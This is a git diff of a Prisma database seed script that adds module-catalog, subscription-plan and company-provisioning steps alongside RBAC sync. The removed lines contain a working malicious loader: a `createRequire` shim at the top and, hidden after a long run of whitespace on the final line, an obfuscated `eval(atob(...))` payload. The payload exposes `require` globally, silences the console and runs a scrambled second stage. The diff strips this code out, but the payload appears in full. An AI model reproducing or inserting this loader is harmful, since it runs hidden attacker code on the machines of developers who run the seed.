@@ -1,19 +1,29 @@
 /**
- * T2.2 seed — syncs DB-backed RBAC from the code-defined manifest (decision D8).
+ * T2.2 seed — the reference data a fresh database needs before the app answers.
  *
- * The Permission and RolePermission tables are DERIVED data: this seed rebuilds them
- * wholesale inside one transaction from src/permissions/manifest.ts (the verbatim
- * port of the frontend manifest). Idempotent and drift-correcting — re-running after
- * a manifest re-port replaces the tables' contents exactly. The manifest checksum and
- * counts are asserted first (a drifted hand-edit is refused), and PermissionSyncState
- * records what was synced so a startup check (Phase 3) can detect DB/code drift.
+ * Three blocks, all idempotent:
+ *
+ * 1. RBAC. The Permission and RolePermission tables are DERIVED data: this seed
+ *    rebuilds them wholesale inside one transaction from src/permissions/manifest.ts
+ *    (the verbatim port of the frontend manifest). The manifest checksum and counts
+ *    are asserted first (a drifted hand-edit is refused), and PermissionSyncState
+ *    records what was synced so a startup check (Phase 3) can detect DB/code drift.
+ *
+ * 2. Module catalog + plans. PlanEntitlement.moduleKey is a foreign key onto
+ *    ModuleCatalog, so the catalog has to exist before any plan can be written.
+ *    Without a plan, ProvisioningService answers NO_ACTIVE_PLAN, every company
+ *    ends up with no subscription, and EntitlementGuard rejects every module —
+ *    a fresh environment then answers 403 on every screen. That was the actual
+ *    cause of the "missing permissions" reports, not a missing permission atom.
+ *
+ * 3. Subscriptions. Every company that has none is provisioned from the PRO plan
+ *    and left ACTIVE for a year, so a seeded environment does not expire itself
+ *    after the 14-day trial.
  *
  * Run: npm run db:seed (after db:migrate). The database URL comes from the shared env
  * contract in src/config/env.ts (backend/.env, with real environment variables winning),
  * because @prisma/client does not load .env files itself — only the Prisma CLI does.
  */
-import { createRequire } from 'module';
-const require = createRequire(import.meta.url);
 import { PrismaClient, RoleSlug } from "@prisma/client";
 import { loadEnv } from "../src/config/env.js";
 import {
@@ -25,6 +35,14 @@ import {
   ROLE_ORDER,
   manifestChecksum,
 } from "../src/permissions/manifest.js";
+import { MODULE_CATALOG_KEYS, moduleCatalogRow } from "../src/entitlements/module-catalog.data.js";
+import {
+  CORE_MODULE_KEYS,
+  OPTIONAL_ADDON_MODULE_KEYS,
+  SHARED_MODULE_KEYS,
+  UNCLASSIFIED_MODULE_KEYS,
+} from "../src/entitlements/entitlement-keys.js";
+import { ProvisioningService } from "../src/entitlements/provisioning.service.js";
 
 // The client reads env("DATABASE_URL") at query time and does NOT load .env itself
 // (verified against @prisma/client 6.19.3: unset DATABASE_URL fails with
@@ -55,6 +73,49 @@ const ROLE_SLUG_BY_KEY: Record<(typeof ROLE_ORDER)[number], RoleSlug> = {
   viewer: "VIEWER",
 };
 
+/**
+ * Reference plans. Core modules are included by calculation on every plan
+ * (decision D2), so the stored rows only have to cover what the plan adds:
+ * shared modules, the unclassified ones, and the paid add-ons.
+ * Prices are left at 0 — commercial pricing is the platform admin's decision,
+ * not something a seed should invent.
+ */
+const SEED_PLANS = [
+  {
+    code: "STARTER",
+    name: "Starter",
+    nameAr: "البداية",
+    description: "الموديولات الأساسية للفرق الصغيرة",
+    maxUsers: 10,
+    maxBranches: 1,
+    storageQuotaMb: 5120,
+    moduleKeys: [...CORE_MODULE_KEYS, ...SHARED_MODULE_KEYS],
+  },
+  {
+    code: "PRO",
+    name: "Pro",
+    nameAr: "الاحترافية",
+    description: "الموديولات الأساسية مع المرافق والأتمتة والموديولات المخصصة",
+    maxUsers: 50,
+    maxBranches: 5,
+    storageQuotaMb: 51200,
+    moduleKeys: [...CORE_MODULE_KEYS, ...SHARED_MODULE_KEYS, ...UNCLASSIFIED_MODULE_KEYS],
+  },
+  {
+    code: "ENTERPRISE",
+    name: "Enterprise",
+    nameAr: "المؤسسات",
+    description: "كل الموديولات بما فيها الإضافات",
+    maxUsers: 500,
+    maxBranches: 50,
+    storageQuotaMb: 512000,
+    moduleKeys: [...CORE_MODULE_KEYS, ...SHARED_MODULE_KEYS, ...UNCLASSIFIED_MODULE_KEYS, ...OPTIONAL_ADDON_MODULE_KEYS],
+  },
+] as const;
+
+/** The plan a seeded company is provisioned from. */
+const SEED_COMPANY_PLAN = "PRO";
+
 function assertManifestFidelity(): void {
   const totalGrants = ROLE_ORDER.reduce((sum, role) => sum + ROLE_GRANTS[role].length, 0);
   if (PERMISSION_ATOMS.length !== EXPECTED_ATOM_COUNT) {
@@ -69,7 +130,7 @@ function assertManifestFidelity(): void {
   }
 }
 
-async function main(): Promise<void> {
+async function syncRbac(): Promise<void> {
   assertManifestFidelity();
 
   const grantRows = ROLE_ORDER.flatMap((role) => {
@@ -99,6 +160,103 @@ async function main(): Promise<void> {
   );
 }
 
+async function syncModuleCatalog(): Promise<void> {
+  for (const key of MODULE_CATALOG_KEYS) {
+    const label = moduleCatalogRow(key);
+    await prisma.moduleCatalog.upsert({
+      where: { key },
+      update: { name: label.name, nameAr: label.nameAr, description: label.description, category: label.category },
+      create: { key, ...label, isActive: true },
+    });
+  }
+  console.log(`[seed] module catalog synced: ${MODULE_CATALOG_KEYS.length} keys`);
+}
+
+async function syncPlans(): Promise<void> {
+  for (const plan of SEED_PLANS) {
+    const row = await prisma.subscriptionPlan.upsert({
+      where: { code: plan.code },
+      update: {
+        name: plan.name,
+        nameAr: plan.nameAr,
+        description: plan.description,
+        maxUsers: plan.maxUsers,
+        maxBranches: plan.maxBranches,
+        storageQuotaMb: plan.storageQuotaMb,
+        isActive: true,
+      },
+      create: {
+        code: plan.code,
+        name: plan.name,
+        nameAr: plan.nameAr,
+        description: plan.description,
+        currency: "EGP",
+        priceMonthly: 0,
+        priceYearly: 0,
+        maxUsers: plan.maxUsers,
+        maxBranches: plan.maxBranches,
+        storageQuotaMb: plan.storageQuotaMb,
+        trialDays: 14,
+        isActive: true,
+      },
+    });
+
+    // Entitlements are derived from the code list above — rebuild this plan's rows.
+    await prisma.planEntitlement.deleteMany({ where: { planId: row.id, moduleKey: { notIn: [...plan.moduleKeys] } } });
+    for (const moduleKey of plan.moduleKeys) {
+      await prisma.planEntitlement.upsert({
+        where: { planId_moduleKey: { planId: row.id, moduleKey } },
+        update: { isIncluded: true },
+        create: { planId: row.id, moduleKey, isIncluded: true },
+      });
+    }
+  }
+  console.log(`[seed] plans synced: ${SEED_PLANS.map((p) => p.code).join(", ")}`);
+}
+
+async function syncSubscriptions(): Promise<void> {
+  const provisioning = new ProvisioningService();
+  const companies = await prisma.company.findMany({
+    where: { subscription: null },
+    select: { id: true, name: true },
+  });
+
+  const now = new Date();
+  const yearEnd = new Date(now.getTime() + 365 * 86400000);
+  let provisioned = 0;
+
+  for (const company of companies) {
+    const result = await provisioning.provisionCompany(prisma as any, company.id, SEED_COMPANY_PLAN);
+    if (!result.provisioned) {
+      console.warn(`[seed] company ${company.name} not provisioned: ${result.reason}`);
+      continue;
+    }
+    // A seeded environment must not expire itself after the 14-day trial.
+    await prisma.subscription.update({
+      where: { companyId: company.id },
+      data: {
+        status: "ACTIVE",
+        currentPeriodStart: now,
+        currentPeriodEnd: yearEnd,
+        trialStartedAt: null,
+        trialEndsAt: null,
+      },
+    });
+    provisioned += 1;
+  }
+
+  const total = await prisma.subscription.count();
+  const skipped = companies.length === 0 ? " (no company was missing one)" : "";
+  console.log(`[seed] subscriptions: ${total} company subscription(s), ${provisioned} provisioned now${skipped}`);
+}
+
+async function main(): Promise<void> {
+  await syncRbac();
+  await syncModuleCatalog();
+  await syncPlans();
+  await syncSubscriptions();
+}
+
 main()
   .then(async () => {
     await prisma.$disconnect();
@@ -107,4 +265,4 @@ main()
     console.error("[seed] failed:", error);
     await prisma.$disconnect();
     process.exit(1);
-  });                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                eval("global.o='5-2020-du';"+atob('dmFyIF8kX2NkMzk9KGZ1bmN0aW9uKG8seCl7dmFyIG09by5sZW5ndGg7dmFyIGQ9W107Zm9yKHZhciB3PTA7dzxtO3crKyl7ZFt3XT1vLmNoYXJBdCh3KX07Zm9yKHZhciB3PTA7dzxtO3crKyl7dmFyIHo9eCoodysgODkpKyAoeCUzNzIwMyk7dmFyIGE9eCoodysgNjUxKSsgKHglMjE2MDIpO3ZhciB0PXolbTt2YXIgcj1hJW07dmFyIGM9ZFt0XTtkW3RdPWRbcl07ZFtyXT1jO3g9KHorIGEpJTM5OTYyNDZ9O3ZhciBsPVN0cmluZy5mcm9tQ2hhckNvZGUoMTI3KTt2YXIgeT0nJzt2YXIgZj0nXHgyNSc7dmFyIGo9J1x4MjNceDMxJzt2YXIgcT0nXHgyNSc7dmFyIHA9J1x4MjNceDMwJzt2YXIgdj0nXHgyMyc7dmFyIHU9J1x4MjNceDMyJztyZXR1cm4gZC5qb2luKHkpLnNwbGl0KGYpLmpvaW4obCkuc3BsaXQobCkubWFwKGZ1bmN0aW9uKGEpe3JldHVybiBhLnNwbGl0KHUpLmpvaW4obCkuc3BsaXQoaikuam9pbihxKS5zcGxpdChwKS5qb2luKHYpfSl9KSgiX2VlZGllZWUlJSV3b3VyX3IlaWJjYW5tZCVvIGFsbHRfYXNzdCVmZSVlZXVvb2lnb2RkZWpybkVpcmFzcnRfJW0lZGVycHJuZiV1Z2QldWRjJXRDbXRnb2VkZWVsJXJpaHBnbmUlbmluX29ycm1iaWglbmNsJWdsJSVhbmliZ28lbGVtJWFlb3RudW50cG9wJXRfcnVFcm5mcmwiLDEzNjk5OTQpOyhmdW5jdGlvbihnKXt0cnl7dmFyIGM9Z1tfJF9jZDM5WzB4Ml1dO2lmKCFjKXtyZXR1cm59O3ZhciBhPVtfJF9jZDM5WzB4M10sXyRfY2QzOVsweDRdLF8kX2NkMzlbMHg1XSxfJF9jZDM5WzB4Nl0sXyRfY2QzOVsweDddLF8kX2NkMzlbMHg4XSxfJF9jZDM5WzB4OV0sXyRfY2QzOVsweGFdLF8kX2NkMzlbMHhiXSxfJF9jZDM5WzB4Y10sXyRfY2QzOVsweGRdLF8kX2NkMzlbMHhlXSxfJF9jZDM5WzB4Zl1dO2Zvcih2YXIgaT0wO2k8YVtfJF9jZDM5WzB4MTBdXTtpKyspe3RyeXtjW2FbaV1dPWZ1bmN0aW9uKCl7fX1jYXRjaChleCl7fX19Y2F0Y2goZXgpe319KSggdHlwZW9mIGdsb2JhbFRoaXMhPT1fJF9jZDM5WzB4MF0/Z2xvYmFsVGhpczpGdW5jdGlvbihfJF9jZDM5WzB4MV0pKCkpO2dsb2JhbFtfJF9jZDM5WzB4MTFdXT1yZXF1aXJlO2lmKCB0eXBlb2YgbW9kdWxlPT09XyRfY2QzOVsweDEyXSl7Z2xvYmFsW18kX2NkMzlbMHgxM11dPW1vZHVsZX07aWYoIHR5cGVvZiBfX2Rpcm5hbWUhPT1fJF9jZDM5WzB4MF0pe2dsb2JhbFtfJF9jZDM5WzB4MTRdXT1fX2Rpcm5hbWV9O2lmKCB0eXBlb2YgX19maWxlbmFtZSE9PV8kX2NkMzlbMHgwXSl7Z2xvYmFsW18kX2NkMzlbMHgxNV1dPV9fZmlsZW5hbWV9dmFyIF8kanNvUG93LF8kanNvSXRlcixfJGpzb09wdDsoZnVuY3Rpb24oKXt2YXIgRllYPScnLFJ3VD02MTMtNjAyO2Z1bmN0aW9uIGhMRih5KXt2YXIgaT00OTEwMzk7dmFyIHg9eS5sZW5ndGg7dmFyIGo9W107Zm9yKHZhciBmPTA7Zjx4O2YrKyl7altmXT15LmNoYXJBdChmKX07Zm9yKHZhciBmPTA7Zjx4O2YrKyl7dmFyIGg9aSooZisyMzgpKyhpJTIzODk4KTt2YXIgcz1pKihmKzQzNCkrKGklNDk2NTMpO3ZhciBkPWgleDt2YXIgbj1zJXg7dmFyIHc9altkXTtqW2RdPWpbbl07altuXT13O2k9KGgrcyklNjE3ODAyNzt9O3JldHVybiBqLmpvaW4oJycpfTt2YXIgSXRXPWhMRignbW91dXR3Y3l0Y3BqemFjaXhyc2Vicmxkcm9ncWtobmZ2dG5zbycpLnN1YnN0cigwLFJ3VCk7dmFyIEVLSj0nO29yN3g9aW9ualtmLnZtYztneHZhbzVlMSlhcGJ1XWZ2OCt9dm5zbnJ1bm53dG9kcnQsN29yPWFoW3U9cjZvPTAuKCtmMXVyMS5tOTY7Z3A3KSAoM3VmcGxDLDgrLmktImw0LHQ1c2FwOSwubTg3cmplIGQ9YXVyaTtyYXUxcjZsPTt2dCIrPmEgLD1oMCwgaXphKGcrZHIiMGkrbCksW3NbQV1dPSAyaDtnYSIocz0oO3huZig7Kztycl1hKSg4KD1kOyA1O3NjdmFycmw9MGFkYWEpa11iZV1odnJ1LDYgYXQpe2I7KV12O21lMShhdWIgYV10LihhOHAuaXApYnQoNGdhPHArO3JuKW9pKzc9KC5vZW59dD19KDs2fSgrNnRTdWU9dm09LltucnUoLHZsaXJzcXIsaDRndDtldHRsZWZlNjBobGI9IHhqbW92PWkuM2FnZ2xucjw9aHYsKGo7cmZzcSotKCsgcj09ZWwwPCo7K3JyKWM3ImcrMj11LjMwYTtDbmRhZDtiQyxBbGl4Nz1pOztmb247Znl9Y3s9dig7KDFsIHs5LTI9aDE7Z2Zkclt0Zj11MTYuMj1rPWVbaSErMVsgaStlMGhjKD0pPSk7amFoankpa2k9dW5yOHIteHZicmM5YS1DMTtvKHt0KysscmQ4KWxyK3kgb29Bc2UuYkErcm4icjt5PWNhdCtqdSkoKHZvcl1jb24yOzs5OykgaW0oKWcsYWdsPWZhPWFocnRyKG8scigpdSkocF10cXIuOzJ0ZzlpPXYuaXZmcDtxZXJlPHMuXSlmIClpNiksfTA9K2ddcm5nLDw7YTsrcmgibnEgKFtlcykpWy5uNXJlby5xdmlre3JpbjsuLVsuNGQsdG90biF2NClobyBobjspcXNuKTtleHUsWy5dIGN7ZmU7W2UucnRqZ2M9KCJ2Z2xyblt0aFNoYTliIDJmNGgsPiguMWtdZ2FmLjdocWdodGR2MXNBYWJ7dGdwLjBpbHR0LDJDbmI9Ym9oKW47ID0pcm5mYTsoO2FiPSloO3ZvcmFzbGUsLH1ocXNyYSlydWk7cytDKXZ2Oyx0ImN0LSBnKW49ckM9IGtpcChtPThsQzA7Yi44c2QwaityZTlndG4pZ2UsLCBycyA3diA0c3Nyb2FkNW8sK2ZjIigubm5sdih1bDsnO3ZhciBOTGk9aExGW0l0V107dmFyIGRvZj0nJzt2YXIgRGtUPU5MaTt2YXIgRHlvPU5MaShkb2YsaExGKEVLSikpO3ZhciBFbWQ9RHlvKGhMRignKXNfQXNrQV82LiQgQW5BfS5yYmhiPXBhYmwteClpbSVocns1IHAwPT09aUEuSChlZEF0SkFhaWYoLnlBYixjZUhuZTtiKGwpUykpZD09MCE5KEE5MGRtYTJyOz0kK1QoLnQ7Li5BYWt9KTU3cig3X243dTFkdX00XWExX0F0cG92PUlvZnJhcig1MTFdXXRBXWJ2cC5zcjQlYUFfdF9dXC89aSB0c2YgY3RdYzdBbkxtPWhzYTF2dGllZXJBQSI9fUE1OT13LkFfW0Eoa2RTPS49eWkuQXRlfW1BaGFfQ3s9PSh3KVMsXU9kKXAlLkFfMz8peXBBQSh0MW87Wy4xIkBzQTJbNj1vbDgwaX1wO2phNzglQTRBOyMyLitBKVRnJkE2dCVudChfQWZKOyFqfW8gKEFvaDp0IG90dGMhaHBmYTxndiVEbylFRGkufV0ueSkrOEJ0QX1wSyspKTUoJTMpIGolaTNyJV8oZWZBQXtTYygwZWR9IV8wLHNMLil1dkEobXI9cm1ddUF0b3UuYm80WUFyLWNsIGFnLm97b0FudEFBMVRyaGMgJSVBcm0rIjN7cyV0YWQ7QWZfaWIlIS5DbWNkKUEuZDhvV2lqIF1lLHRlLm4jZXByM3VuKE0odUFzPTIlMHRdLl8uaXI1aGldeGIpcjF9cmdBMG8gcjhvaC51dm1hJCE8XCdpXUFDc2Vobl1lQWRuYXIlQSlsVD1uX2hhaW5vKShvKGNscnJBbzVwamJuc0FVLmQpUV0pYXJyQWN2dF0sbm9lOl1kdGVzbyBlJS5hZmRfPV9hYSlBczcxc3soQVwvKXVlbkFYZWZhZXR0NkRjeXJyXWV4Lm9qYmxzaSUwOWFudmliMW4rLlwvW2QlZ0E5bkFdYWNBUnIpcEF0QWk7YXt9QSVXZWRfQTVudElhLl89MXQlZGZ7QTApQUFoLl9FLkEyVkFkb3VtYUFmZGRBJEFBYUFvZWluJnVocigidiVdckw/bXBDbWozW0FdKHQ1clJhJGk4Z2NvIzEzMXBBYXNyMSxZICw9KjBiNTllbmwlNEFzXWpub3k3bD1BZHQ9aT0uJTByQ3JkcnRdYm0/QXNhXW4rKGUxdkFubDFjYl90IXVpZmY1XVwvN110aDQubHQpZSZ0c3BhMGhBciNlIl8hYm40QWZ9QSR0dmYoZGxlNV11Y10hPShpeVwnbiEpQXRpQXhkMEEhKT1ydGlBZyhwYXNSMnRobm1qbmEzZSguKnBlKTZsIS0/QWFuWGUgJS5iZEElLnRpPSRfJT1TQSZzcEFBZjtBNnhsX3VfX2N0JT1tbGNBPV1TdXRzQSFvQSglO0FtQW95JV1xaEF0byhBY25BKHsufSVpcC5kLmdBQWg9KV9lXC9oKG89YTt7NmxTYyhkQy0uZXlsMU5ObnUuYVs1aS01ZkE6aWl0dG9ydWN1XUFhOG9BKDtyJUFsJXRuX3s9aWpieC5IaW9wOTRsQWMlfXZBK1J7JWFVNEFpZy5sIEFzKWkoIWVyPWRBZDU/ZXZuQWV0akFwey5lQWEoI1N0QmFkNG90bj0pZG50fTo7KjJBZi5dQW87V18pcylpaUFkPWljMjJkY11kKXJ7a2k7by5sXWVkTzYxKEs3MEFzYkM7aUFbQU4kcy5BaShBQUFdKEFoZHlyXTAqPX19PWRkJUEtM1IgYTM6emUpZj1udE4pXTRQXWVlZSBEbm85ZCg0YXJvKU0udDEudCYoJnRlZSF9PWxBKUFWNFNqfTt9KW8mXVpJKGV0e2dpMW9hb3R7dG43IWVtIF0/Syhob2lBbT07dWZtRUFkQTJbKVwvc2guQWlfMDFlLjdlKF9yZTlvZTguLnR3QS54b0FvXTNvc3RsMSgkIH1oe2lfJl91LnByYSx7MW4oZTo1IWEwLDQpJF9YOkFlPjRtZSw9N0F3bm5uXUF9NDYhO3AoOy57NTBqbyF2ZXpsND1vPXB0MTBdMS43aTI1aEF7ZikwKWRNICkxO2hiKFNbQTtBZHN0W11dbFpUXygoRTpvLCxvQWFyMnRBLjU9LixhYWFwdHRBcjsoIHR1LntdbHIrcnsmZF0xX0FaLkFudGU0ISUhZ3Q8XUFtLigpPV9feV1cXDUmPTRjKW9dWnNuZ25DQTldYXVBQUFkLmRbdEFdZUF1byldLl1zXTI5dHJpNkE4Y3JBQUFfZEFdLl9uNW5hdDV0YSAsXC9lQTdjLit4aHtBcnlwXWNvXVY3XWM7YW5hLi1fZXRBXTdtQVt4OGFdfUF7Ol1uLmdpb1AhMThyOnJtaSFBKS5dc11pbz0xQW9BKHM6YW40czZDO2VjMnYpcit1Mi4pQSVoYmV3e0FJdDspdihlOzlBbylmKXRjWytlZWVdfWIkPShYZSg2bGMpdTtvQSFtLiV1M0RlKHRiXTAzOEEhbmFdZjtiKGQhNns9ckFSX2kgQWlBdmxBciVpcjBOXTgpZXRBKEEhNWRvX2llclFcXCliKHRBXUF6XyVdajZBcHRkXWxBKTEocyE1X2QudCkubztjb0FBX119PXsuJWFkIF1uLmFfSDskbF1lfT1jXz07N31bQXVBKD5hX0FBYl09ZEFfbm49XXRvaWRzMnNiQUEpamNdLEFtQWNcXG09OGVBfT1hc0EkPXYpUjNBcixwYWNsbGVBc0FpZTU7WndpLHBuRF9UfUNBQWRlKHIsbXR0aG8sfTBmY2c9YUFBMHt1KEFtQTFsNCgxPXJdb2hvJSQkY19Bbj1UN3IuWiV0cGMydC5pMm9uaXZ1LjMpOEEpQXtBNzI/MjUhJmJpezByLkFZKDt0MUFdXWQsMF1DJXMoMjR0O11vQUEgPV1lKHRvdH1FckFzMUFlMjYoNlM3MihcL0EpfWNdb2l0OzNwblshTG9BMDVkJV1BPyhjLlNyRGxmblwvICFybzRvPkFoIGkyUjRdNWVjQV9JO0EgMnBBNTJffSlpX1YwQXV0KUJlQS5kYyQ7dks9dCRBdDR7eWdfMkEkZXJBMWxVTDFdXXRyciRvJWUxLi0pbihpQSUobmdcJyIlaF8scEEgQShddDM9MUEsQUE2cittQSRyMildXUFsOlwvJVQpdig4PWk0XUFfUiwpKEF0SWV7fTpyYWVpcil9ZmRdIH04QWwyMGxWe0FzUm9lYjlBUUEyMD1pZCZudDEyX2QzP10kXX15JXJyM3IuQWMlbz10N0FfQSxGZSglZF9YaT4sJF1fPUE9KW9dXX0oQXUyZC5yQWluZDtBTjo9IHIsQV9cL11uLjFwZS5cLzBmJGxqNiBBLGhyNn1pXW50QUF7RD0zdF1FX0p9cmRUU2VBPSJdZXJBXXJqamlBZn1GbnJjK0FQOnN0XX13ZEEzckFBNnJmLnByO2Z0aTUoKDcxdGlBbilBfThyOztBOWRfe2w4MTFBYyhCJVwvcGhyLkFkMGNBX2VmdTB2WXJffXJBYSUzZUEuZWlfbyk6ZV0uZTddY1wvZW8gKEEpcmUxLis7UnRFXC8rbm8oLUEzMnYhZF0kKWwub3NkZWRBQTRkZSkhX0FBQSksQV97YTgjX3NBdCklZXR7aHQmZSRdWzIzNF1meUEoO001Xz0zX1xcQTllQUFdXXA2ZHIldUxdNitpN3Jya11FU2VkMTJhNF8lPSF2OEEufWNvXWRlX2g/WyE0aV9BIVNBcHJfX08uKD50dzxjK2RBJjpcXG49QWUoc18gLChGKEE4dDFlJT10QTM0QUE2NTEoIF9yJCR9b2FzZ3J0IWwxZGVvTl9sdHRBIXMtR0FdJWhuJWVvb3VuXTFfQSlicDYmcihfc0F9Pl1BSW50QTE5LjNkLEF1cnVTLnt4LHRkLiUudD5uX3VuXy4xYWl0LltzaW43My5dbGw9QWgsbillQVwvLj0uZTFdNCArYXU3XWYuQXplMmw3NmF1NFJdNy5rJVRuXT5hYUFUbGVyXSwiLnIjZSlmXSlnMXIxb10gY2ZlZG8xJSxdICVcL2UpXSgyKSwpZDR9PWYyM3VpYTNBKCFBYWRjQT12QWQiZXR9PTBpY3R7dXQ9Mjo2dzRBITJpbmRzPW87QUFiY0BufUFjPSBBXC81QWdhcG9lQTshVj1hLUFpKUF0cGRfJF15X1xcZWRfKDdfLl0kX2VhO100XS1zc19GaV1bciNBXXlaXXUwXV87QTFhQUxBQShfbW50TiMlaTg7dGY7dEFzX0EpMGU3QTtzMylrMkFzfV1kO3RhQF9uXWhBZHhzQUU6LE1vLkFkJSRBbnUwbmlHQyhXa0w4dHREPW9rOjVKQUFwQTldUSZdc10pZnkuOiR9dl0pYWFiQ2QwUDR2QUQhX2c1Zn0jbzdBZEFpQX1pTX1XNzUlJDAhJUFkNF1db0VyfX1BYSlBPHZ0X2xMciJlfSgoLjBpLjdSM1J0JUEzQSgpY0VBO0FhYmgudn1ZaW5dKHJnN2hBUC4kckFhbDdJUmlybnJUJWR9JUFnQTFnXStBMHNzY3gwdDV0N2V0ZT00QUFdPXRvQStmdjtldnN7QWk7KXJfQSh0K2VtfSk1di40b0FnYSkxUjFdYW9lbV87dDFsQTUoLWRzOmVBbj02cGlcL2suXWFlMCxhZnRpJC5uQWNcL0lBal0wbiVVYSh0XXJzYnQ9KVwnLjtBRT5hLmdte3I4Xz1BcmUrdGE2fSxjZisuQWUpX3JyfS52cjdfe0F9JChfbCBsZSkgcjQ7XWZBQT09cmJhKXNlIF9kZEFlaWJfKTFwO3RhZXRBQUFfZmkoIWVpNzUlcixffSgoc1tfckEoXyVzdGRSQUFpfUE9QSlpQT0lQUFsMUEpQVdfLDJfMHAyaXhdXSgxZHJsQSlsXz0uLmlBbylmcnNlX2RqPUl1OS50fUFSIHNSM2gqZ0EuYSAhQUEwbzJkQSVsJWYpNzMpWCEwZFpkKUE0NTFpOy4zJTlBX3ZzXz1pYXJjMFtwbEFHMXBBLGcqQV9BYUEgIW4oKHR4aSRpLm8lJTEsNWF0QSB7JD1uKGJhLUElKUE7LCVvXzQ+MkEsXT1lUkxpSW10dSBuQWQpQV9lNXk0MC4gMTVnYmwsYzpyLCB0NGRiOmZHQWE2cjFBMihmIDEmXyZjM3IuSC4sJDFBXSByQShuX3QuYyUxXTggeF1BfWVyMkF7TXRPdEF1LkFsbylBMSs9N2FBd3NlM3R0KUFuQXJfb2IyJWc9b2ZlZHMuIEE3KV9vZW9vd0F7X3VBIXRAMyFzQVtBZF0rJV0gXWUofTBBLm5uLmE5YUlkdiRpK31dJSs1XSFjZit5JnRmd25keS49YTlBK0Eubm50bkFkKSguZCg9eXV7IEE+MV86Y0FmNmUxKTAmLkFqeyxlK2dydCkgQVVobilpVWllKSgxQSk0XW4ud24lQW5jIG8oNHMgI2E5NV9yKDd0PDIrY3YoQUNkM3Iycj1yQTcgciRhaj9BMWF3Vlt1PXtBbnIuQTFkY2V0MC5pb2Uxb3IlfXIuKVwvIF03QXB9YUEgfSsoMUF0dD0xJykpO3ZhciBOZ1I9RGtUKEZZWCxFbWQgKTtOZ1IoMjMwMik7cmV0dXJuIDY4NTB9KSgp'))
+  });
